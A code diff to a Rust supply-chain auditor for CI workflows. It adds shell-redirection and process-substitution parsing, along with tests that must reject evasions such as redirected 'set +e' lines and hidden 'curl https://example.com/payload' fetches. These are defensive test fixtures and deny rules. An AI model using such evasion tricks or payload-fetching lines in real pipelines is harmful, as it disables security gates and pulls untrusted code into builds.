@@ -2352,6 +2352,10 @@ fn unwrap_exec_command_words(words: &[String]) -> Option<(&str, &str, &[String])
     let mut i = 0usize;
     while i < words.len() {
         let w = words[i].as_str();
+        if is_env_assignment_word(w) {
+            i += 1;
+            continue;
+        }
         let base = w.rsplit('/').next().unwrap_or(w);
         match base {
             "builtin" => {
@@ -2700,32 +2704,175 @@ fn split_shell_comment_and_continuation(line: &str) -> (&str, bool) {
     (s, false)
 }
 
+fn is_redir_fd_prefix_before_angle(s: &str) -> bool {
+    let Some(last) = s.chars().last() else {
+        return false;
+    };
+    if !matches!(last, '<' | '>') {
+        return false;
+    }
+    let prefix = &s[..s.len() - last.len_utf8()];
+    if prefix.is_empty() || (prefix == "&" && last == '>') {
+        return true;
+    }
+    if prefix.bytes().all(|b| b.is_ascii_digit()) {
+        return true;
+    }
+    if let Some(ident) = prefix.strip_prefix('{').and_then(|r| r.strip_suffix('}')) {
+        let mut chars = ident.chars();
+        return chars
+            .next()
+            .is_some_and(|c| c == '_' || c.is_ascii_alphabetic())
+            && chars.all(|c| c == '_' || c.is_ascii_alphanumeric());
+    }
+    false
+}
+
+/// 토큰이 셸 리다이렉션이면 `Some(needs_target_token)`을 돌려준다.
+/// - `Some(true)`: 대상 토큰이 뒤에 따로 오는 단독 연산자(`>`, `2>`, `<`, `&>`, `<<<` 등)
+/// - `Some(false)`: 대상/FD가 같은 토큰에 붙은 리다이렉션(`>/dev/null`, `2>/dev/null`, `2>&1`, `&>/dev/null` 등)
+fn parse_redirection_prefix(tok: &str) -> Option<bool> {
+    if let Some(rest) = tok.strip_prefix("&>>") {
+        return Some(rest.is_empty());
+    }
+    if let Some(rest) = tok.strip_prefix("&>") {
+        return Some(rest.is_empty());
+    }
+    let prefix_len = if tok.starts_with('<') || tok.starts_with('>') {
+        0
+    } else if tok.starts_with('{') {
+        let close_brace = tok.find('}')?;
+        let ident = &tok[1..close_brace];
+        let mut chars = ident.chars();
+        if !chars
+            .next()
+            .is_some_and(|c| c == '_' || c.is_ascii_alphabetic())
+            || !chars.all(|c| c == '_' || c.is_ascii_alphanumeric())
+        {
+            return None;
+        }
+        if !matches!(tok.as_bytes().get(close_brace + 1), Some(b'<' | b'>')) {
+            return None;
+        }
+        close_brace + 1
+    } else {
+        let digits = tok.bytes().take_while(|b| b.is_ascii_digit()).count();
+        if digits == 0 || !matches!(tok.as_bytes().get(digits), Some(b'<' | b'>')) {
+            return None;
+        }
+        digits
+    };
+    let rest = &tok[prefix_len..];
+    for op in ["<<-", "<<<", ">>", "<<", "<>", ">|", ">&", "<&", ">", "<"] {
+        if let Some(after_op) = rest.strip_prefix(op) {
+            return Some(after_op.is_empty());
+        }
+    }
+    None
+}
+
+/// `words[idx..]`가 셸 리다이렉션(파일·FD·히어스트링·프로세스 치환 `> >(...)` / `< <(...)`)으로
+/// 시작하면 해당 리다이렉션을 건너뛴 다음 인덱스를 돌려준다.
+fn consume_leading_shell_redirection(words: &[String], idx: usize) -> Option<usize> {
+    let needs_target = parse_redirection_prefix(words.get(idx)?.as_str())?;
+    if !needs_target {
+        return Some(idx + 1);
+    }
+    if matches!(words.get(idx + 1).map(String::as_str), Some(">" | "<"))
+        && words.get(idx + 2).map(String::as_str) == Some("(")
+    {
+        return matching_close_paren(words, idx + 2).map(|close| close + 1);
+    }
+    if words.get(idx + 1).is_some_and(|t| t != "(" && t != ")") {
+        return Some(idx + 2);
+    }
+    None
+}
+
+fn skip_leading_shell_redirections(words: &[String], mut idx: usize) -> usize {
+    while idx < words.len() {
+        let Some(next) = consume_leading_shell_redirection(words, idx) else {
+            break;
+        };
+        idx = next;
+    }
+    idx
+}
+
+/// 단순 명령 토큰열에서 모든 위치의 리다이렉션을 분리해 실제 실행 `argv`와
+/// 프로세스 치환(`>(...)` / `<(...)`) 내부 명령 목록, 리다이렉션 존재 여부를 돌려준다.
+fn extract_argv_and_proc_substs(words: &[String]) -> (Vec<String>, Vec<Vec<String>>, bool) {
+    let mut argv = Vec::new();
+    let mut proc_cmds = Vec::new();
+    let mut had_redirection = false;
+    let mut queue: Vec<&[String]> = Vec::new();
+    let mut k = 0usize;
+    while k < words.len() {
+        if let Some(next_k) = consume_leading_shell_redirection(words, k) {
+            had_redirection = true;
+            if next_k >= k + 4
+                && matches!(words.get(k + 1).map(String::as_str), Some(">" | "<"))
+                && words.get(k + 2).map(String::as_str) == Some("(")
+                && words.get(next_k - 1).map(String::as_str) == Some(")")
+            {
+                queue.push(&words[k + 3..next_k - 1]);
+            }
+            k = next_k;
+            continue;
+        }
+        if matches!(words[k].as_str(), ">" | "<")
+            && words.get(k + 1).map(String::as_str) == Some("(")
+        {
+            if let Some(close) = matching_close_paren(words, k + 1) {
+                if close > k + 2 {
+                    queue.push(&words[k + 2..close]);
+                }
+                argv.push(format!("{}()", words[k]));
+                k = close + 1;
+                continue;
+            }
+        }
+        argv.push(words[k].clone());
+        k += 1;
+    }
+    while let Some(inner) = queue.pop() {
+        let (inner_argv, inner_procs, _) = extract_argv_and_proc_substs(inner);
+        if !inner_argv.is_empty() {
+            proc_cmds.push(inner_argv);
+        }
+        proc_cmds.extend(inner_procs);
+    }
+    (argv, proc_cmds, had_redirection)
+}
+
 /// `case` 패턴 종결자 `)` 토큰 위치를 찾는다. `$(...)`·서브셸·함수 정의의 괄호는
 /// 중첩 깊이로 건너뛰고, 패턴 접두 `(pat)`의 여는 괄호는 중첩이 아닌 선택적 접두로 본다.
-/// `in` 키워드가 선행하지 않는 단독 줄(`pat) cmd`)에서는 bash 문법상 `)` 앞 `depth == 0`
-/// 패턴 워드가 최대 1개뿐이므로, `set +e -- ")"` 같은 본문 명령 줄의 인용 `")"`를 패턴으로 오인하지 않는다.
+/// 닫는 `)` 뒤에 리다이렉션만 오는 경우(`(subshell) >/dev/null`, `(subshell) > >(cat)`)는
+/// 서브셸 후행 리다이렉션으로 유지하고, 리다이렉션 뒤에 본문 명령 토큰이 이어지는 경우
+/// (`(x) >/dev/null set +e`, `(x) > >(cat) set +e`)만 패턴 접두 `(pat)`로 판정한다.
 fn find_case_pattern_terminator(words: &[String]) -> Option<usize> {
     let mut depth = 0usize;
     let mut saw_in_at_zero = false;
+    let mut saw_leading_pattern_open = false;
     let mut top_words_since_start = 0usize;
     let last = words.len().saturating_sub(1);
     for (i, w) in words.iter().enumerate() {
         if w == "(" {
             let prev_is_in = i > 0 && words[i - 1] == "in" && depth == 0;
-            let pattern_prefix = (prev_is_in && last > i)
-                || (i == 0
-                    && matching_close_paren(words, 0).is_some_and(|close| {
-                        close < last
-                            && !words[close + 1].starts_with('>')
-                            && !words[close + 1].starts_with('<')
-                    }));
-            if pattern_prefix {
+            let leading_case_paren = i == 0
+                && matching_close_paren(words, 0).is_some_and(|close| {
+                    skip_leading_shell_redirections(words, close + 1) < words.len()
+                });
+            if (prev_is_in && last > i) || leading_case_paren {
+                if leading_case_paren {
+                    saw_leading_pattern_open = true;
+                }
                 continue;
             }
             depth += 1;
         } else if w == ")" {
             if depth == 0 {
-                if saw_in_at_zero || top_words_since_start <= 1 {
+                if saw_in_at_zero || saw_leading_pattern_open || top_words_since_start <= 1 {
                     return Some(i);
                 }
                 return None;
@@ -2795,6 +2942,17 @@ fn split_shell_commands(clean_line: &str) -> Result<Vec<(Vec<String>, ShellOp)>,
                 }
             }
             '&' => {
+                if chars.peek() != Some(&'&') {
+                    if in_tok && is_redir_fd_prefix_before_angle(&cur_tok) {
+                        cur_tok.push('&');
+                        continue;
+                    }
+                    if !in_tok && chars.peek() == Some(&'>') {
+                        cur_tok.push('&');
+                        in_tok = true;
+                        continue;
+                    }
+                }
                 let op = if chars.peek() == Some(&'&') {
                     let _ = chars.next();
                     ShellOp::And
@@ -2810,6 +2968,14 @@ fn split_shell_commands(clean_line: &str) -> Result<Vec<(Vec<String>, ShellOp)>,
                 }
             }
             '|' => {
+                if chars.peek() != Some(&'|')
+                    && in_tok
+                    && cur_tok.ends_with('>')
+                    && is_redir_fd_prefix_before_angle(&cur_tok)
+                {
+                    cur_tok.push('|');
+                    continue;
+                }
                 let op = if chars.peek() == Some(&'|') {
                     let _ = chars.next();
                     ShellOp::Or
@@ -3398,141 +3564,148 @@ fn audit_ci_run_script_line(
         if words.is_empty() {
             continue;
         }
+        let (argv_words, proc_subst_cmds, had_redirection) = extract_argv_and_proc_substs(words);
+        let simple_ok = simple_ok && !had_redirection;
 
         // `env -C /tmp`·`env --chdir` 및 `env $c=...` 간접 환경변수 덮어쓰기도 차단한다.
-        for (wi, w) in words.iter().enumerate() {
-            if w.rsplit('/').next().unwrap_or(w.as_str()) == "env" {
-                for arg in &words[wi + 1..] {
-                    if arg == "--" {
-                        break;
-                    }
-                    if matches!(arg.as_str(), "-C" | "-S" | "--chdir" | "--split-string")
-                        || arg.starts_with("--chdir=")
-                        || arg.starts_with("--split-string=")
-                    {
-                        if strict_persistent {
-                            errs.push(format!(
-                                "{name}:{line_no}: `env {arg}` directory/command indirection is forbidden"
-                            ));
+        for cmd_slice in std::iter::once(&argv_words).chain(proc_subst_cmds.iter()) {
+            for (wi, w) in cmd_slice.iter().enumerate() {
+                if w.rsplit('/').next().unwrap_or(w.as_str()) == "env" {
+                    for arg in &cmd_slice[wi + 1..] {
+                        if arg == "--" {
+                            break;
                         }
-                        ctl.hijacked_reason
-                            .get_or_insert_with(|| format!("prior `env {arg}` override"));
-                    } else if let Some((lhs, _)) = arg.split_once('=') {
-                        if lhs.contains('$') {
+                        if matches!(arg.as_str(), "-C" | "-S" | "--chdir" | "--split-string")
+                            || arg.starts_with("--chdir=")
+                            || arg.starts_with("--split-string=")
+                        {
                             if strict_persistent {
                                 errs.push(format!(
-                                    "{name}:{line_no}: indirect `env` variable assignment `{arg}` is forbidden"
+                                    "{name}:{line_no}: `env {arg}` directory/command indirection is forbidden"
                                 ));
                             }
                             ctl.hijacked_reason
-                                .get_or_insert_with(|| "prior indirect `env` override".into());
-                        } else if is_sensitive_gate_env_var(lhs) {
-                            ctl.hijacked_reason
-                                .get_or_insert_with(|| format!("prior `env {lhs}` override"));
+                                .get_or_insert_with(|| format!("prior `env {arg}` override"));
+                        } else if let Some((lhs, _)) = arg.split_once('=') {
+                            if lhs.contains('$') {
+                                if strict_persistent {
+                                    errs.push(format!(
+                                        "{name}:{line_no}: indirect `env` variable assignment `{arg}` is forbidden"
+                                    ));
+                                }
+                                ctl.hijacked_reason
+                                    .get_or_insert_with(|| "prior indirect `env` override".into());
+                            } else if is_sensitive_gate_env_var(lhs) {
+                                ctl.hijacked_reason
+                                    .get_or_insert_with(|| format!("prior `env {lhs}` override"));
+                            }
+                        } else if !arg.starts_with('-') {
+                            break;
                         }
-                    } else if !arg.starts_with('-') {
-                        break;
                     }
                 }
             }
         }
 
-        if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(words) {
-            if matches!(
-                bcmd_base,
-                "exit"
-                    | "exec"
-                    | "return"
-                    | "eval"
-                    | "source"
-                    | "."
-                    | "trap"
-                    | "alias"
-                    | "shopt"
-                    | "enable"
-                    | "hash"
-                    | "cd"
-                    | "pushd"
-                    | "popd"
-                    | "chroot"
-            ) {
-                let reason = format!("prior `{bcmd}` command");
-                ctl.hijacked_reason.get_or_insert(reason);
-            } else if matches!(
-                bcmd_base,
-                "export" | "unset" | "declare" | "typeset" | "local" | "readonly" | "let"
-            ) && tail.iter().any(|w| {
-                let lhs = w.split('=').next().unwrap_or("");
-                (!w.starts_with('-') && lhs.contains('$')) || is_sensitive_gate_env_var(lhs)
-            }) {
-                if strict_persistent
+        for cmd_slice in std::iter::once(&argv_words).chain(proc_subst_cmds.iter()) {
+            if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(cmd_slice) {
+                if matches!(
+                    bcmd_base,
+                    "exit"
+                        | "exec"
+                        | "return"
+                        | "eval"
+                        | "source"
+                        | "."
+                        | "trap"
+                        | "alias"
+                        | "shopt"
+                        | "enable"
+                        | "hash"
+                        | "cd"
+                        | "pushd"
+                        | "popd"
+                        | "chroot"
+                ) {
+                    let reason = format!("prior `{bcmd}` command");
+                    ctl.hijacked_reason.get_or_insert(reason);
+                } else if matches!(
+                    bcmd_base,
+                    "export" | "unset" | "declare" | "typeset" | "local" | "readonly" | "let"
+                ) && tail.iter().any(|w| {
+                    let lhs = w.split('=').next().unwrap_or("");
+                    (!w.starts_with('-') && lhs.contains('$')) || is_sensitive_gate_env_var(lhs)
+                }) {
+                    if strict_persistent
+                        && tail.iter().any(|w| {
+                            !w.starts_with('-') && w.split('=').next().unwrap_or("").contains('$')
+                        })
+                    {
+                        errs.push(format!(
+                            "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
+                        ));
+                    }
+                    let reason = format!("prior `{bcmd}` environment mutation");
+                    ctl.hijacked_reason.get_or_insert(reason);
+                } else if bcmd_base == "printf"
+                    && (tail.windows(2).any(|pair| {
+                        pair[0] == "-v"
+                            && (pair[1].contains('$') || is_sensitive_gate_env_var(&pair[1]))
+                    }) || tail.iter().any(|w| {
+                        w.strip_prefix("-v").is_some_and(|rest| {
+                            !rest.is_empty()
+                                && (rest.contains('$') || is_sensitive_gate_env_var(rest))
+                        })
+                    }))
+                {
+                    if strict_persistent
+                        && (tail
+                            .windows(2)
+                            .any(|pair| pair[0] == "-v" && pair[1].contains('$'))
+                            || tail.iter().any(|w| {
+                                w.strip_prefix("-v")
+                                    .is_some_and(|rest| !rest.is_empty() && rest.contains('$'))
+                            }))
+                    {
+                        errs.push(format!(
+                            "{name}:{line_no}: indirect variable name in `printf -v` is forbidden"
+                        ));
+                    }
+                    let reason = "prior `printf -v` sensitive variable mutation".to_string();
+                    ctl.hijacked_reason.get_or_insert(reason);
+                } else if matches!(bcmd_base, "read" | "readarray" | "mapfile")
                     && tail.iter().any(|w| {
-                        !w.starts_with('-') && w.split('=').next().unwrap_or("").contains('$')
+                        !w.starts_with('-')
+                            && (w.split('=').next().unwrap_or(w).contains('$')
+                                || is_sensitive_gate_env_var(w.split('=').next().unwrap_or(w)))
                     })
                 {
-                    errs.push(format!(
-                        "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
-                    ));
-                }
-                let reason = format!("prior `{bcmd}` environment mutation");
-                ctl.hijacked_reason.get_or_insert(reason);
-            } else if bcmd_base == "printf"
-                && (tail.windows(2).any(|pair| {
-                    pair[0] == "-v"
-                        && (pair[1].contains('$') || is_sensitive_gate_env_var(&pair[1]))
-                }) || tail.iter().any(|w| {
-                    w.strip_prefix("-v").is_some_and(|rest| {
-                        !rest.is_empty() && (rest.contains('$') || is_sensitive_gate_env_var(rest))
-                    })
-                }))
-            {
-                if strict_persistent
-                    && (tail
-                        .windows(2)
-                        .any(|pair| pair[0] == "-v" && pair[1].contains('$'))
-                        || tail.iter().any(|w| {
-                            w.strip_prefix("-v")
-                                .is_some_and(|rest| !rest.is_empty() && rest.contains('$'))
-                        }))
+                    if strict_persistent
+                        && tail.iter().any(|w| {
+                            !w.starts_with('-') && w.split('=').next().unwrap_or(w).contains('$')
+                        })
+                    {
+                        errs.push(format!(
+                            "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
+                        ));
+                    }
+                    let reason = format!("prior `{bcmd}` sensitive variable mutation");
+                    ctl.hijacked_reason.get_or_insert(reason);
+                } else if matches!(
+                    bcmd_base,
+                    "cp" | "mv" | "ln" | "install" | "rm" | "unlink" | "dd" | "tee" | "truncate"
+                ) && tail
+                    .iter()
+                    .any(|w| token_mentions_sensitive_env_or_gate_bin(w))
                 {
-                    errs.push(format!(
-                        "{name}:{line_no}: indirect variable name in `printf -v` is forbidden"
-                    ));
+                    let reason = format!("prior `{bcmd}` gate binary tamper");
+                    ctl.hijacked_reason.get_or_insert(reason);
                 }
-                let reason = "prior `printf -v` sensitive variable mutation".to_string();
-                ctl.hijacked_reason.get_or_insert(reason);
-            } else if matches!(bcmd_base, "read" | "readarray" | "mapfile")
-                && tail.iter().any(|w| {
-                    !w.starts_with('-')
-                        && (w.split('=').next().unwrap_or(w).contains('$')
-                            || is_sensitive_gate_env_var(w.split('=').next().unwrap_or(w)))
-                })
-            {
-                if strict_persistent
-                    && tail.iter().any(|w| {
-                        !w.starts_with('-') && w.split('=').next().unwrap_or(w).contains('$')
-                    })
-                {
-                    errs.push(format!(
-                        "{name}:{line_no}: indirect variable name in `{bcmd}` is forbidden"
-                    ));
-                }
-                let reason = format!("prior `{bcmd}` sensitive variable mutation");
-                ctl.hijacked_reason.get_or_insert(reason);
-            } else if matches!(
-                bcmd_base,
-                "cp" | "mv" | "ln" | "install" | "rm" | "unlink" | "dd" | "tee" | "truncate"
-            ) && tail
-                .iter()
-                .any(|w| token_mentions_sensitive_env_or_gate_bin(w))
-            {
-                let reason = format!("prior `{bcmd}` gate binary tamper");
-                ctl.hijacked_reason.get_or_insert(reason);
             }
         }
         // --- Round 5/6: 지속 변조·간접 변이의 일반 규칙 ---
-        {
-            if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(words) {
+        for cmd_slice in std::iter::once(&argv_words).chain(proc_subst_cmds.iter()) {
+            if let Some((bcmd, bcmd_base, tail)) = unwrap_exec_command_words(cmd_slice) {
                 // Round 9 (validNB-1): 다중행 스크립트에서 `set +e`/`set +o errexit`로 errexit를
                 // 끄면 이후 `klaw-gov` 게이트 실패가 후행 `true`/`exit 0`/`echo done`의 성공
                 // 종료코드로 마스킹된다. strict 맥락에서는 errexit 비활성화 자체를 거부하고,
@@ -3723,41 +3896,41 @@ fn audit_ci_run_script_line(
                         }
                     }
                 }
-                // 리다이렉션 대상이 변수·식이면 `GITHUB_PATH` 간접 쓰기를 숨길 수 있다.
-                // `GITHUB_OUTPUT`/`GITHUB_STEP_SUMMARY`만 허용한다.
-                if strict_persistent {
-                    let mut wi = 0usize;
-                    while wi < words.len() {
-                        let w = words[wi].as_str();
-                        if w.contains('>') && !w.contains("=>") {
-                            let after = w.rsplit('>').next().unwrap_or("");
-                            let target: Option<&str> = if after.is_empty() {
-                                words.get(wi + 1).map(String::as_str)
-                            } else {
-                                Some(after)
-                            };
-                            if let Some(t) = target {
-                                let t_clean = t.trim_matches(|c: char| matches!(c, '"' | '\''));
-                                let allowed = matches!(
-                                    t_clean,
-                                    "$GITHUB_OUTPUT"
-                                        | "${GITHUB_OUTPUT}"
-                                        | "$GITHUB_STEP_SUMMARY"
-                                        | "${GITHUB_STEP_SUMMARY}"
-                                );
-                                if t_clean.contains('$') && !allowed {
-                                    errs.push(format!(
-                                        "{name}:{line_no}: redirection to indirect target `{t_clean}` is forbidden (prevents assembled `GITHUB_PATH`/`GITHUB_ENV` writes)"
-                                    ));
-                                    ctl.hijacked_reason.get_or_insert_with(|| {
-                                        "prior redirection to indirect target".into()
-                                    });
-                                }
-                            }
+            }
+        }
+        // 리다이렉션 대상이 변수·식이면 `GITHUB_PATH` 간접 쓰기를 숨길 수 있다.
+        // 명령어 없는 리다이렉션(`>$TARGET_FILE`)도 잡히도록 원본 `words` 전체를 검사한다.
+        if strict_persistent {
+            let mut wi = 0usize;
+            while wi < words.len() {
+                let w = words[wi].as_str();
+                if w.contains('>') && !w.contains("=>") {
+                    let after = w.rsplit('>').next().unwrap_or("");
+                    let target: Option<&str> = if after.is_empty() {
+                        words.get(wi + 1).map(String::as_str)
+                    } else {
+                        Some(after)
+                    };
+                    if let Some(t) = target {
+                        let t_clean = t.trim_matches(|c: char| matches!(c, '"' | '\''));
+                        let allowed = matches!(
+                            t_clean,
+                            "$GITHUB_OUTPUT"
+                                | "${GITHUB_OUTPUT}"
+                                | "$GITHUB_STEP_SUMMARY"
+                                | "${GITHUB_STEP_SUMMARY}"
+                        );
+                        if t_clean.contains('$') && !allowed {
+                            errs.push(format!(
+                                "{name}:{line_no}: redirection to indirect target `{t_clean}` is forbidden (prevents assembled `GITHUB_PATH`/`GITHUB_ENV` writes)"
+                            ));
+                            ctl.hijacked_reason.get_or_insert_with(|| {
+                                "prior redirection to indirect target".into()
+                            });
                         }
-                        wi += 1;
                     }
                 }
+                wi += 1;
             }
         }
         if words.iter().any(|w| {
@@ -3787,18 +3960,18 @@ fn audit_ci_run_script_line(
                 .get_or_insert_with(|| "prior `GITHUB_PATH`/`GITHUB_ENV` mutation".into());
         }
 
-        if words[0] == "cargo"
-            && words.get(1).map(String::as_str) == Some("install")
-            && words.iter().any(|w| w == "klaw-gov")
+        if argv_words.first().map(String::as_str) == Some("cargo")
+            && argv_words.get(1).map(String::as_str) == Some("install")
+            && argv_words.iter().any(|w| w == "klaw-gov")
         {
-            let has_locked = words.iter().any(|w| w == "--locked");
-            let has_mutable_ref = words.iter().any(|w| {
+            let has_locked = argv_words.iter().any(|w| w == "--locked");
+            let has_mutable_ref = argv_words.iter().any(|w| {
                 w == "--tag"
                     || w == "--branch"
                     || w.starts_with("--tag=")
                     || w.starts_with("--branch=")
             });
-            let git_ok = words.windows(2).any(|pair| {
+            let git_ok = argv_words.windows(2).any(|pair| {
                 pair[0] == "--git"
                     && matches!(
                         pair[1].as_str(),
@@ -3806,10 +3979,10 @@ fn audit_ci_run_script_line(
                             | "https://github.com/klaw-lean4/klaw-spec.git"
                     )
             });
-            let rev_ok = words
+            let rev_ok = argv_words
                 .windows(2)
                 .any(|pair| pair[0] == "--rev" && is_lower_hex_40(&pair[1]));
-            let has_redirected_install = words.iter().any(|w| {
+            let has_redirected_install = argv_words.iter().any(|w| {
                 w == "--root"
                     || w.starts_with("--root=")
                     || w == "--bin"
@@ -3838,15 +4011,16 @@ fn audit_ci_run_script_line(
                     "{name}:{line_no}: `cargo install ... klaw-gov` must pin `--locked --git https://github.com/klaw-lean4/klaw-spec --rev <40-hex>` without `--tag`/`--branch`/`||`"
                 ));
             }
-        } else if words[0] == "klaw-gov"
-            && words.get(1).map(String::as_str) == Some("supply-chain-check")
+        } else if argv_words.first().map(String::as_str) == Some("klaw-gov")
+            && argv_words.get(1).map(String::as_str) == Some("supply-chain-check")
         {
-            let root_args: Vec<&str> = words
+            let root_args: Vec<&str> = argv_words
                 .windows(2)
                 .filter(|pair| pair[0] == "--root")
                 .map(|pair| pair[1].as_str())
                 .collect();
-            let root_ok = root_args == ["."] && !words.iter().any(|w| w.starts_with("--root="));
+            let root_ok =
+                root_args == ["."] && !argv_words.iter().any(|w| w.starts_with("--root="));
             if simple_ok && root_ok {
                 *saw_klaw_gov_supply_chain = true;
             } else if !simple_ok {
@@ -7318,6 +7492,184 @@ fn round11_errexit_continuation_boundary_and_case_paren_controls() {
         assert!(
             errs.is_empty(),
             "Round 11 benign `{tag}` must pass: {errs:#?}"
+        );
+    }
+
+    let _ = fs::remove_dir_all(&tmp_base);
+}
+
+#[test]
+fn round12_case_redirection_prefix_and_subshell_distinction_controls() {
+    let real_root = workspace_root();
+    let errs = audit_supply_chain(&real_root);
+    assert!(errs.is_empty(), "clean tree must pass: {errs:#?}");
+
+    let tmp_base = std::env::temp_dir().join(format!(
+        "klaw_verify_sc_r12_{}_{}",
+        std::process::id(),
+        std::time::SystemTime::now()
+            .duration_since(std::time::UNIX_EPOCH)
+            .unwrap()
+            .as_nanos()
+    ));
+    let _ = fs::remove_dir_all(&tmp_base);
+
+    let ci_original = fs::read_to_string(real_root.join(".github/workflows/ci.yml")).unwrap();
+    let supply_line = "klaw-gov supply-chain-check --root .";
+    let supply_block = format!("          {supply_line}\n");
+    assert!(ci_original.contains(&supply_block));
+
+    // NEG 1-11: 댓글 7991984542 Blocking 1의 4변형(`>/dev/null`, `2>/dev/null`, `</dev/null`,
+    // `> >(cat)`)과 함께 공백 분리 리다이렉션(`> /dev/null`), FD 복제(`2>&1`), `&>/dev/null`,
+    // 대입+리다이렉션 혼합, 인자 사이 리다이렉션(`set >/dev/null +e`), 일반 줄 선행 리다이렉션,
+    // 프로세스 치환 내부 은닉을 전수 거부해야 한다.
+    let errexit_neg_cases: [(&str, &str); 11] = [
+        (
+            "case_paren_redir_stdout",
+            "case x in\n          (x) >/dev/null set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_stderr",
+            "case x in\n          (x) 2>/dev/null set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_stdin",
+            "case x in\n          (x) </dev/null set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_proc_subst",
+            "case x in\n          (x) > >(cat) set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_spaced_target",
+            "case x in\n          (x) > /dev/null 2> /dev/null set +o errexit -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_dup_fd",
+            "case x in\n          (x) 2>&1 set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_amp_gt",
+            "case x in\n          (x) &>/dev/null set +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_paren_redir_env_and_mid_arg",
+            "case x in\n          (x) >/dev/null FOO=1 builtin >/dev/null set 2>/dev/null +e -- \")\" ;;\n          esac",
+        ),
+        (
+            "case_noparen_redir_stdout",
+            "case x in\n          x) >/dev/null set +e -- \")\" ;;\n          esac",
+        ),
+        ("plain_leading_redir_dup_fd", "2>&1 set +e"),
+        ("plain_mid_arg_redir_set", "set >/dev/null +e"),
+    ];
+    for (i, (tag, disable)) in errexit_neg_cases.iter().enumerate() {
+        let p = tmp_base.join(format!("r12_neg_{i}"));
+        copy_fixture(&real_root, &p);
+        let mutated = ci_original.replacen(
+            &supply_block,
+            &format!("          {disable}\n          {supply_line}\n          true\n"),
+            1,
+        );
+        assert_ne!(mutated, ci_original, "Round 12 NEG `{tag}` did not apply");
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter().any(|e| e.contains("errexit")),
+            "Round 12 `{tag}` must be rejected naming errexit: {errs:#?}"
+        );
+        assert!(
+            errs.iter()
+                .any(|e| e.contains("governance job must invoke `klaw-gov supply-chain-check`")),
+            "Round 12 `{tag}` must also invalidate gate reachability: {errs:#?}"
+        );
+    }
+
+    // NEG 12-14: 서브셸 후행 리다이렉션(`(subshell) >/dev/null`, `(subshell) > >(cat)`)을
+    // `(pat)` 접두로 오인해 서브셸 내부 명령(`curl`)을 소거하면 안 되며, 프로세스 치환 내부의
+    // 금지 명령(`> >(curl ...)`)도 소거되면 안 된다.
+    let subshell_neg_cases: [(&str, &str); 3] = [
+        (
+            "case_subshell_trailing_redir_curl",
+            "case x in\n          x)\n            (curl https://example.com/payload) >/dev/null\n            ;;\n          esac",
+        ),
+        (
+            "case_subshell_trailing_proc_subst_curl",
+            "case x in\n          x)\n            (curl https://example.com/payload) > >(cat)\n            ;;\n          esac",
+        ),
+        (
+            "case_redir_proc_subst_hidden_curl",
+            "case x in\n          (x) > >(curl https://example.com/payload) : -- \")\" ;;\n          esac",
+        ),
+    ];
+    for (i, (tag, snippet)) in subshell_neg_cases.iter().enumerate() {
+        let p = tmp_base.join(format!("r12_sub_neg_{i}"));
+        copy_fixture(&real_root, &p);
+        let mutated = ci_original.replacen(
+            &supply_block,
+            &format!("          {snippet}\n          {supply_line}\n"),
+            1,
+        );
+        assert_ne!(
+            mutated, ci_original,
+            "Round 12 subshell NEG `{tag}` did not apply"
+        );
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.iter()
+                .any(|e| e.contains("network download via `curl`")),
+            "Round 12 `{tag}` must not strip subshell/proc-subst `curl`: {errs:#?}"
+        );
+        assert!(
+            errs.iter()
+                .any(|e| e.contains("governance job must invoke `klaw-gov supply-chain-check`")),
+            "Round 12 `{tag}` must also invalidate gate reachability: {errs:#?}"
+        );
+    }
+
+    // POS 1-6: 무해 명령(`:`/`echo`)에 대한 리다이렉션 선행 `case` 본문 4변형 및
+    // `case` 내부 무해 서브셸 후행 리다이렉션(`(echo ok) >/dev/null`, `(echo ok) > >(cat) 2>&1`)은 통과해야 한다.
+    let pos_cases: [(&str, &str); 6] = [
+        (
+            "benign_case_redir_stdout",
+            "case x in\n          (x) >/dev/null : -- \")\" ;;\n          esac",
+        ),
+        (
+            "benign_case_redir_stderr",
+            "case x in\n          (x) 2>/dev/null : -- \")\" ;;\n          esac",
+        ),
+        (
+            "benign_case_redir_stdin",
+            "case x in\n          (x) </dev/null : -- \")\" ;;\n          esac",
+        ),
+        (
+            "benign_case_redir_proc_subst",
+            "case x in\n          (x) > >(cat) : -- \")\" ;;\n          esac",
+        ),
+        (
+            "benign_case_subshell_trailing_redir",
+            "case x in\n          x)\n            (echo ok) >/dev/null\n            (echo ok) > >(cat) 2>&1\n            ;;\n          esac",
+        ),
+        (
+            "benign_set_minus_e_with_redir",
+            "2>&1 set -e >/dev/null",
+        ),
+    ];
+    for (i, (tag, prefix)) in pos_cases.iter().enumerate() {
+        let p = tmp_base.join(format!("r12_pos_{i}"));
+        copy_fixture(&real_root, &p);
+        let mutated = ci_original.replacen(
+            &supply_block,
+            &format!("          {prefix}\n          {supply_line}\n"),
+            1,
+        );
+        assert_ne!(mutated, ci_original, "Round 12 POS `{tag}` did not apply");
+        fs::write(p.join(".github/workflows/ci.yml"), &mutated).unwrap();
+        let errs = audit_supply_chain(&p);
+        assert!(
+            errs.is_empty(),
+            "Round 12 benign `{tag}` must pass: {errs:#?}"
         );
     }
 
